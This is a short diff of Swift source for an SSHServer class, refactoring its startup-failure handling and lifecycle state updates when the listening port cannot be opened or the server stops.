@@ -9993,12 +13590,10 @@ public final class SSHServer: ObservableObject {
                 listener.start(queue: self.queue)
                 self.listener = listener
             } catch {
+                self.lifecycle = .failed
+                self.listener = nil
                 self.log?("ssh: could not open port \(self.port): \(error)")
-                DispatchQueue.main.async {
-                    self.startCompletion?(false)
-                    self.startCompletion = nil
-                    self.isRunning = false
-                }
+                self.finishStart(false)
                 return
             }
         }
@@ -10011,6 +13606,7 @@ public final class SSHServer: ObservableObject {
             self.sessions.removeAll()
             self.listener?.cancel()
             self.listener = nil
+            self.lifecycle = .idle
             if self.keepAliveActive {
                 self.keepAliveActive = false
                 BackgroundKeepAlive.stop()
